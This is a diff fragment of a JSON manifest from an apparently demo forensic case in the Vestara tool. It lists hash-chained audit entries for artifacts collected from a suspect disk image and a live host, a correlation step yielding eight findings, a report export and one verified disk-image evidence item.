+        "entry_hash": "e0cc17451ace5e5502f03b83c59435a9ef0744ec63558c2e8326b810a8feb969",
+        "evidence_id": null,
+        "prev_hash": "fad8e537e60cec79718756a9cafa8929c3c0cc3648ddc8287ede77960594da0f",
+        "seq": 7,
+        "timestamp": "2026-11-15T17:38:31.845996Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "artifact_id": "ART-disk-image-offline-root-bash-history",
+          "blake2b": "31f8e953d1214f046e715dcd9ceb0c0f832095452c931fcf4b0e7e16d52770df",
+          "playbook_id": "disk-image-offline",
+          "sha256": "fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912",
+          "size_bytes": 233,
+          "source_origin": "offline:/root/.bash_history",
+          "step_id": "root-bash-history"
+        },
+        "entry_hash": "cef71b397ea9a713e7b2f432a5a3738936ae713f80086120a9ae2fd8aab46f4d",
+        "evidence_id": null,
+        "prev_hash": "e0cc17451ace5e5502f03b83c59435a9ef0744ec63558c2e8326b810a8feb969",
+        "seq": 8,
+        "timestamp": "2026-11-15T17:38:31.849555Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-running-processes",
+          "blake2b": "dc2eeb7b2dec8cbf8e4d912e056145b5df8f8443d39816f15fb3e0b04d974936",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485",
+          "size_bytes": 106,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_processes",
+          "step_id": "running-processes"
+        },
+        "entry_hash": "9bdac76b9002b729e491e8937c0748aa0222018723c285f8208052037897b8b0",
+        "evidence_id": null,
+        "prev_hash": "cef71b397ea9a713e7b2f432a5a3738936ae713f80086120a9ae2fd8aab46f4d",
+        "seq": 9,
+        "timestamp": "2026-11-15T17:38:31.864763Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-network-sockets",
+          "blake2b": "ca3dac7716d8f4332096a24c7401a3187a5e6317165a9380b7408671d57c86ba",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e",
+          "size_bytes": 63,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_network_sockets",
+          "step_id": "network-sockets"
+        },
+        "entry_hash": "38d1a57f05b27bfe395b9455d78af897794f48fae4ff7095215a24295d43e554",
+        "evidence_id": null,
+        "prev_hash": "9bdac76b9002b729e491e8937c0748aa0222018723c285f8208052037897b8b0",
+        "seq": 10,
+        "timestamp": "2026-11-15T17:38:31.867652Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-logged-in-users",
+          "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+          "size_bytes": 0,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_logged_in_users",
+          "step_id": "logged-in-users"
+        },
+        "entry_hash": "a27f0f4cd5c68af94063790bb362805a2ae18b7133eab0a183b08ac7cb06babc",
+        "evidence_id": null,
+        "prev_hash": "38d1a57f05b27bfe395b9455d78af897794f48fae4ff7095215a24295d43e554",
+        "seq": 11,
+        "timestamp": "2026-11-15T17:38:31.867652Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-live-auth-log",
+          "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+          "size_bytes": 0,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_auth_log",
+          "step_id": "live-auth-log"
+        },
+        "entry_hash": "a6701fe41ed2b7946029b576c135db4d4c7988d6a6073531ba6aa6593e34e089",
+        "evidence_id": null,
+        "prev_hash": "a27f0f4cd5c68af94063790bb362805a2ae18b7133eab0a183b08ac7cb06babc",
+        "seq": 12,
+        "timestamp": "2026-11-15T17:38:31.868702Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-live-cron",
+          "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+          "size_bytes": 0,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_cron",
+          "step_id": "live-cron"
+        },
+        "entry_hash": "c410bc85352a01fbcad6a24276aa3c5b596c66df2c8526dbf47e54545edf6009",
+        "evidence_id": null,
+        "prev_hash": "a6701fe41ed2b7946029b576c135db4d4c7988d6a6073531ba6aa6593e34e089",
+        "seq": 13,
+        "timestamp": "2026-11-15T17:38:31.869788Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "live",
+          "artifact_id": "ART-linux-compromise-live-live-ssh-keys",
+          "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+          "playbook_id": "linux-compromise-live",
+          "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+          "size_bytes": 0,
+          "source_origin": "live_ssh://root@10.0.2.15:22/live_ssh_keys",
+          "step_id": "live-ssh-keys"
+        },
+        "entry_hash": "cfed4e5272c2882c4d32b7c18d1dca7714523ddcc65e79b31e9e691d3e6cd4ed",
+        "evidence_id": null,
+        "prev_hash": "c410bc85352a01fbcad6a24276aa3c5b596c66df2c8526dbf47e54545edf6009",
+        "seq": 14,
+        "timestamp": "2026-11-15T17:38:31.869788Z"
+      },
+      {
+        "action": "CORRELATION_COMPLETED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "finding_ids": [
+            "FND-VESTARA-RULE-001-7591bc2eea",
+            "FND-VESTARA-RULE-002-ec764812fb",
+            "FND-VESTARA-RULE-003-2b061b4775",
+            "FND-VESTARA-RULE-004-adc316fe6e",
+            "FND-VESTARA-RULE-005-bb920f010a",
+            "FND-VESTARA-RULE-006-3b940f8959",
+            "FND-VESTARA-RULE-007-8d9e9d0974",
+            "FND-VESTARA-RULE-008-acb54dae4e"
+          ],
+          "findings_count": 8,
+          "timeline_events_count": 17
+        },
+        "entry_hash": "05a0a95d543a03460727caff8922eb322f95adb240d7eaa845afb97cbbfa14d1",
+        "evidence_id": null,
+        "prev_hash": "cfed4e5272c2882c4d32b7c18d1dca7714523ddcc65e79b31e9e691d3e6cd4ed",
+        "seq": 15,
+        "timestamp": "2026-11-15T17:38:31.957513Z"
+      },
+      {
+        "action": "REPORT_EXPORTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "output_dir": "D:\\CODING\\Operating Systems\\Vestara OS\\proof\\v0.1\\sample-case-report"
+        },
+        "entry_hash": "77ea62400a54f29462f433e27c27e04ae87726968af22661419ff4fa69d69ba0",
+        "evidence_id": null,
+        "prev_hash": "05a0a95d543a03460727caff8922eb322f95adb240d7eaa845afb97cbbfa14d1",
+        "seq": 16,
+        "timestamp": "2026-11-15T17:38:31.972287Z"
+      }
+    ],
+    "evidence_items": [
+      {
+        "acquired_at": "2026-11-15T17:38:31.757414Z",
+        "acquisition_mode": "offline",
+        "blake2b": "c71a3de975d8eff0baea1a85506829dfa15724a59a5fd0f78ebb97df4fda4ee9",
+        "evidence_id": "EV-DISK-001",
+        "image_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\evidence\\EV-DISK-001.raw",
+        "label": "Gateway Root Disk Image",
+        "protection_state": "FILE_IMAGE_SOURCE",
+        "sha256": "6b816509e8a8db5a844dba9f6897dd3f9c4f59dcc64e034d4538696e1c76d6ba",
+        "size_bytes": 33792,
+        "source_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\suspect-disk.img",
+        "verification_status": "VERIFIED_OK",
+        "verified_at": "2026-11-15T17:38:31.796573Z"
+      }
+    ],
+    "exported_at": "2026-11-15T17:38:32.063123Z",
+    "schema": "vestara.manifest.v1"
+  }
+}
